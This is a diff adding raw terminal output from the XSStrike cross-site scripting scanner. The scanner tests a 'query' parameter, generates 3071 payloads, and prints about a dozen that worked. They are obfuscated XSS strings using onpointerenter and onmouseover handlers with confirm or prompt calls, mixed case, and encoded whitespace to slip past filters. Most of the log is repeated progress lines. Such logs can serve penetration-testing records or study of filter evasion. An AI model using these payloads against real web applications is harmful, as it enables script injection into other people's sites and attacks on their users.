@@ -1,0 +1,458 @@
+[91m
+	XSStrike [97mv3.1.5
+[0m
+[97m[~][0m Checking for DOM vulnerabilities [0m
+[92m[+][0m WAF Status: [92mOffline[0m [0m
+[93m[!][0m Testing parameter: query [0m
+[93m[!][0m Reflections found: 1 [0m
+[97m[~][0m Analysing reflections [0m
+[97m[~][0m Generating payloads [0m
+[93m[!][0m Payloads generated: 3071 [0m
+[97m[~][0m Progress: 1/3071
+ [0m
+[97m[~][0m Progress: 2/3071
+ [0m
+[97m[~][0m Progress: 3/3071
+ [0m
+[97m[~][0m Progress: 4/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <D3v%0aONpoIntErenter+=+a=prompt,a()%0dx>v3dm0s [0m
+[93m[!][0m Efficiency: 91 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 5/3071
+ [0m
+[97m[~][0m Progress: 6/3071
+ [0m
+[97m[~][0m Progress: 7/3071
+ [0m
+[97m[~][0m Progress: 8/3071
+ [0m
+[97m[~][0m Progress: 9/3071
+ [0m
+[97m[~][0m Progress: 10/3071
+ [0m
+[97m[~][0m Progress: 11/3071
+ [0m
+[97m[~][0m Progress: 12/3071
+ [0m
+[97m[~][0m Progress: 13/3071
+ [0m
+[97m[~][0m Progress: 14/3071
+ [0m
+[97m[~][0m Progress: 15/3071
+ [0m
+[97m[~][0m Progress: 16/3071
+ [0m
+[97m[~][0m Progress: 17/3071
+ [0m
+[97m[~][0m Progress: 18/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <D3v%0aOnmoUsEOver%09=%09confirm()%0dx>v3dm0s [0m
+[93m[!][0m Efficiency: 91 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 19/3071
+ [0m
+[97m[~][0m Progress: 20/3071
+ [0m
+[97m[~][0m Progress: 21/3071
+ [0m
+[97m[~][0m Progress: 22/3071
+ [0m
+[97m[~][0m Progress: 23/3071
+ [0m
+[97m[~][0m Progress: 24/3071
+ [0m
+[97m[~][0m Progress: 25/3071
+ [0m
+[97m[~][0m Progress: 26/3071
+ [0m
+[97m[~][0m Progress: 27/3071
+ [0m
+[97m[~][0m Progress: 28/3071
+ [0m
+[97m[~][0m Progress: 29/3071
+ [0m
+[97m[~][0m Progress: 30/3071
+ [0m
+[97m[~][0m Progress: 31/3071
+ [0m
+[97m[~][0m Progress: 32/3071
+ [0m
+[97m[~][0m Progress: 33/3071
+ [0m
+[97m[~][0m Progress: 34/3071
+ [0m
+[97m[~][0m Progress: 35/3071
+ [0m
+[97m[~][0m Progress: 36/3071
+ [0m
+[97m[~][0m Progress: 37/3071
+ [0m
+[97m[~][0m Progress: 38/3071
+ [0m
+[97m[~][0m Progress: 39/3071
+ [0m
+[97m[~][0m Progress: 40/3071
+ [0m
+[97m[~][0m Progress: 41/3071
+ [0m
+[97m[~][0m Progress: 42/3071
+ [0m
+[97m[~][0m Progress: 43/3071
+ [0m
+[97m[~][0m Progress: 44/3071
+ [0m
+[97m[~][0m Progress: 45/3071
+ [0m
+[97m[~][0m Progress: 46/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <HTmL%09oNmouseover+=+[8].find(confirm)%0dx> [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 47/3071
+ [0m
+[97m[~][0m Progress: 48/3071
+ [0m
+[97m[~][0m Progress: 49/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <d3v%09onpoInTERenter+=+[8].find(confirm)>v3dm0s [0m
+[93m[!][0m Efficiency: 93 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 50/3071
+ [0m
+[97m[~][0m Progress: 51/3071
+ [0m
+[97m[~][0m Progress: 52/3071
+ [0m
+[97m[~][0m Progress: 53/3071
+ [0m
+[97m[~][0m Progress: 54/3071
+ [0m
+[97m[~][0m Progress: 55/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <a%0aOnmouSEOver%0d=%0d[8].find(confirm)%0dx>v3dm0s [0m
+[93m[!][0m Efficiency: 93 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 56/3071
+ [0m
+[97m[~][0m Progress: 57/3071
+ [0m
+[97m[~][0m Progress: 58/3071
+ [0m
+[97m[~][0m Progress: 59/3071
+ [0m
+[97m[~][0m Progress: 60/3071
+ [0m
+[97m[~][0m Progress: 61/3071
+ [0m
+[97m[~][0m Progress: 62/3071
+ [0m
+[97m[~][0m Progress: 63/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <a%0donmoUseOvER%0a=%0a(confirm)()>v3dm0s [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 64/3071
+ [0m
+[97m[~][0m Progress: 65/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <A%0aoNpOinTerEnter%09=%09(confirm)()>v3dm0s [0m
+[93m[!][0m Efficiency: 91 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 66/3071
+ [0m
+[97m[~][0m Progress: 67/3071
+ [0m
+[97m[~][0m Progress: 68/3071
+ [0m
+[97m[~][0m Progress: 69/3071
+ [0m
+[97m[~][0m Progress: 70/3071
+ [0m
+[97m[~][0m Progress: 71/3071
+ [0m
+[97m[~][0m Progress: 72/3071
+ [0m
+[97m[~][0m Progress: 73/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <a%0aoNpoInTeRenter+=+confirm()%0dx>v3dm0s [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 74/3071
+ [0m
+[97m[~][0m Progress: 75/3071
+ [0m
+[97m[~][0m Progress: 76/3071
+ [0m
+[97m[~][0m Progress: 77/3071
+ [0m
+[97m[~][0m Progress: 78/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <a%09oNMOuseOver+=+[8].find(confirm)>v3dm0s [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 79/3071
+ [0m
+[97m[~][0m Progress: 80/3071
+ [0m
+[97m[~][0m Progress: 81/3071
+ [0m
+[97m[~][0m Progress: 82/3071
+ [0m
+[97m[~][0m Progress: 83/3071
+ [0m
+[97m[~][0m Progress: 84/3071
+ [0m
+[97m[~][0m Progress: 85/3071
+ [0m
+[97m[~][0m Progress: 86/3071
+ [0m
+[97m[~][0m Progress: 87/3071
+ [0m
+[97m[~][0m Progress: 88/3071
+ [0m
+[97m[~][0m Progress: 89/3071
+ [0m
+[97m[~][0m Progress: 90/3071
+ [0m
+[97m[~][0m Progress: 91/3071
+ [0m
+[97m[~][0m Progress: 92/3071
+ [0m
+[97m[~][0m Progress: 93/3071
+ [0m
+[97m[~][0m Progress: 94/3071
+ [0m
+[97m[~][0m Progress: 95/3071
+ [0m
+[97m[~][0m Progress: 96/3071
+ [0m
+[97m[~][0m Progress: 97/3071
+ [0m
+[97m[~][0m Progress: 98/3071
+ [0m
+[97m[~][0m Progress: 99/3071
+ [0m
+[97m[~][0m Progress: 100/3071
+ [0m
+[97m[~][0m Progress: 101/3071
+ [0m
+[97m[~][0m Progress: 102/3071
+ [0m
+[97m[~][0m Progress: 103/3071
+ [0m
+[97m[~][0m Progress: 104/3071
+ [0m
+[97m[~][0m Progress: 105/3071
+ [0m
+[97m[~][0m Progress: 106/3071
+ [0m
+[97m[~][0m Progress: 107/3071
+ [0m
+[97m[~][0m Progress: 108/3071
+ [0m
+[97m[~][0m Progress: 109/3071
+ [0m
+[97m[~][0m Progress: 110/3071
+ [0m
+[97m[~][0m Progress: 111/3071
+ [0m
+[97m[~][0m Progress: 112/3071
+ [0m
+[97m[~][0m Progress: 113/3071
+ [0m
+[97m[~][0m Progress: 114/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <d3v/+/onPOInteRenteR%09=%09a=prompt,a()%0dx>v3dm0s [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 115/3071
+ [0m
+[97m[~][0m Progress: 116/3071
+ [0m
+[97m[~][0m Progress: 117/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <D3V%09OnmOUseover+=+[8].find(confirm)>v3dm0s [0m
+[93m[!][0m Efficiency: 91 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 118/3071
+ [0m
+[97m[~][0m Progress: 119/3071
+ [0m
+[97m[~][0m Progress: 120/3071
+ [0m
+[97m[~][0m Progress: 121/3071
+ [0m
+[97m[~][0m Progress: 122/3071
+ [0m
+[97m[~][0m Progress: 123/3071
+ [0m
+[97m[~][0m Progress: 124/3071
+ [0m
+[97m[~][0m Progress: 125/3071
+ [0m
+[97m[~][0m Progress: 126/3071
+ [0m
+[97m[~][0m Progress: 127/3071
+ [0m
+[97m[~][0m Progress: 128/3071
+ [0m
+[97m[~][0m Progress: 129/3071
+ [0m
+[97m[~][0m Progress: 130/3071
+ [0m
+[97m[~][0m Progress: 131/3071
+ [0m
+[97m[~][0m Progress: 132/3071
+ [0m
+[97m[~][0m Progress: 133/3071
+ [0m
+[97m[~][0m Progress: 134/3071
+ [0m
+[97m[~][0m Progress: 135/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <D3V%09onMouSeover%0a=%0a(prompt)``>v3dm0s [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 136/3071
+ [0m
+[97m[~][0m Progress: 137/3071
+ [0m
+[97m[~][0m Progress: 138/3071
+ [0m
+[97m[~][0m Progress: 139/3071
+ [0m
+[97m[~][0m Progress: 140/3071
+ [0m
+[97m[~][0m Progress: 141/3071
+ [0m
+[97m[~][0m Progress: 142/3071
+ [0m
+[97m[~][0m Progress: 143/3071
+ [0m
+[97m[~][0m Progress: 144/3071
+ [0m
+[97m[~][0m Progress: 145/3071
+ [0m
+[97m[~][0m Progress: 146/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <a%09onPoinTerenTer%0a=%0a(prompt)``>v3dm0s [0m
+[93m[!][0m Efficiency: 94 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 147/3071
+ [0m
+[97m[~][0m Progress: 148/3071
+ [0m
+[97m[~][0m Progress: 149/3071
+ [0m
+[97m[~][0m Progress: 150/3071
+ [0m
+[97m[~][0m Progress: 151/3071
+ [0m
+[97m[~][0m Progress: 152/3071
+ [0m
+[97m[~][0m Progress: 153/3071
+ [0m
+[97m[~][0m Progress: 154/3071
+ [0m
+[97m[~][0m Progress: 155/3071
+ [0m
+[97m[~][0m Progress: 156/3071
+ [0m
+[97m[~][0m Progress: 157/3071
+ [0m
+[97m[~][0m Progress: 158/3071
+ [0m
+[97m[~][0m Progress: 159/3071
+ [0m
+[97m[~][0m Progress: 160/3071
+ [0m
+[97m[~][0m Progress: 161/3071
+ [0m
+[97m[~][0m Progress: 162/3071
+ [0m
+[97m[~][0m Progress: 163/3071
+ [0m
+[97m[~][0m Progress: 164/3071
+ [0m
+[97m[~][0m Progress: 165/3071
+ [0m
+[97m[~][0m Progress: 166/3071
+ [0m
+[97m[~][0m Progress: 167/3071
+ [0m
+[97m[~][0m Progress: 168/3071
+ [0m
+[97m[~][0m Progress: 169/3071
+ [0m
+[97m[~][0m Progress: 170/3071
+ [0m
+[97m[~][0m Progress: 171/3071
+ [0m
+[97m[~][0m Progress: 172/3071
+ [0m
+[97m[~][0m Progress: 173/3071
+ [0m
+[97m[~][0m Progress: 174/3071
+ [0m
+[97m[~][0m Progress: 175/3071
+ [0m
+[97m[~][0m Progress: 176/3071
+ [0m
+[97m[~][0m Progress: 177/3071
+ [0m
+[97m[~][0m Progress: 178/3071
+ [0m
+[97m[~][0m Progress: 179/3071
+ [0m
+[97m[~][0m Progress: 180/3071
+ [0m
+[97m[~][0m Progress: 181/3071
+ [0m
+[97m[~][0m Progress: 182/3071
+ [0m
+[97m[~][0m Progress: 183/3071
+ [0m
+[97m[~][0m Progress: 184/3071
+ [0m
+[97m[~][0m Progress: 185/3071
+ [0m
+[97m[~][0m Progress: 186/3071
+ [0m
+[91m------------------------------------------------------------[0m
+[92m[+][0m Payload: <hTmL%0aonpOinteRentEr%09=%09[8].find(confirm)%0dx// [0m
+[93m[!][0m Efficiency: 92 [0m
+[93m[!][0m Confidence: 10 [0m
+[97m[~][0m Progress: 187/3071
+ [0m
+[97m[~][0m Progress: 188/3071
+ [0m
+[97m[~][0m Progress: 189/3071
+ [0m
+[97m[~][0m Progress: 190/3071
+ [0m
+[97m[~][0m Progress: 191/3071
+ [0m
+[97m[~][0m Progress: 192/3071
+ [0m
+[97m[~][0m Progress: 193/3071
+ [0m
+[97m[~][0m Progress: 194/3071
+ [0m
+[97m[~][0m Progress: 195/3071
+ [0m
+[97m[~][0m Progress: 196/3071
+ [0m
